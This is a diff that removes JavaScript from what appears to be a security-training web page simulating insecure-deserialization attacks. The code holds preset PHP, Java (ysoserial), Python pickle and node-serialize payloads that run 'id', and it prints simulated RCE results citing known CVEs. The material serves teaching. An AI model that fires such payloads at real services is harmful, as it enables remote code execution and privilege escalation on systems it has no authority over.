-function deserPreset(type) {
-  const presets = {
-    'php-rce':   `O:8:"EvilPHP":1:{s:3:"cmd";s:2:"id";}`,
-    'php-admin': `O:4:"User":2:{s:4:"name";s:5:"alice";s:4:"role";s:5:"admin";}`,
-    'java':      `rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcGDdlW...  (ysoserial CommonsCollections1 payload)`,
-    'python':    `cos\nsystem\n(S'id'\ntR.  (pickle RCE payload)`,
-    'node':      `{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('id',function(e,s){console.log(s)})}()"}`,
-  };
-  if (presets[type]) document.getElementById('deser-input').value = presets[type];
-}
-
-function deserExploit() {
-  const lang = document.getElementById('deser-lang').value;
-  const input = document.getElementById('deser-input').value;
-  const out = document.getElementById('deser-out');
-  out.innerHTML = `<span class="prompt">Deserializing with ${lang}...\n${escapeHTML(input.substring(0,80))}...\n\n</span>`;
-
-  setTimeout(() => {
-    if (input.includes('EvilPHP') || input.includes('cmd')) {
-      appendTerm('deser-out', `<span class="error-t">⚡ PHP DESERIALIZATION RCE!\nClass: EvilPHP — __wakeup() magic method triggered!\nCommand: id\nOutput: uid=33(www-data) gid=33(www-data)\n\nGadget chain executed during unserialize()!</span>`);
-    } else if (input.includes('ysoserial') || input.includes('CommonsCollections')) {
-      appendTerm('deser-out', `<span class="error-t">⚡ JAVA DESERIALIZATION RCE!\nGadget chain: CommonsCollections1\nPayload triggers Runtime.exec() during readObject()\nuid=0(root) gid=0(root)\n\nCVE-2015-4852 pattern — WebLogic, JBoss, Jenkins affected!</span>`);
-    } else if (input.includes('cos\nsystem') || input.includes('pickle')) {
-      appendTerm('deser-out', `<span class="error-t">⚡ PYTHON PICKLE RCE!\nos.system() called during unpickling:\nuid=33(www-data) gid=33(www-data)\n\nPickle __reduce__ method executed arbitrary code!</span>`);
-    } else if (input.includes('ND_FUNC') || input.includes('child_process')) {
-      appendTerm('deser-out', `<span class="error-t">⚡ NODE.JS IIFE DESERIALIZATION RCE!\nFunction executed during node-serialize.unserialize():\nuid=0(root) gid=0(root)\n\nNVD CVE-2017-5941 — node-serialize package!</span>`);
-    } else if (input.includes('admin')) {
-      appendTerm('deser-out', `<span class="warn-t">⚡ PRIVILEGE ESCALATION via deserialization!\nDeserialized object has role: admin\nUser elevated without authentication!\n\nObject properties accepted at face value — no validation!</span>`);
-    } else {
-      appendTerm('deser-out', `<span class="success">Deserialized successfully.\nObject: User {name: "alice", role: "user"}\nNo malicious payload detected.</span>`);
-    }
-  }, 500);
-}
-
-// ─── Helpers ───────────────────────────────────────────────────────────────
-function escapeHTML(s) {
-  return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');
-}
-
-// ─── Init ───────────────────────────────────────────────────────────────────
-document.getElementById('csrf-session').textContent = 'sess_' + Math.random().toString(36).substr(2,12);
 </script>
 </body>
 </html>
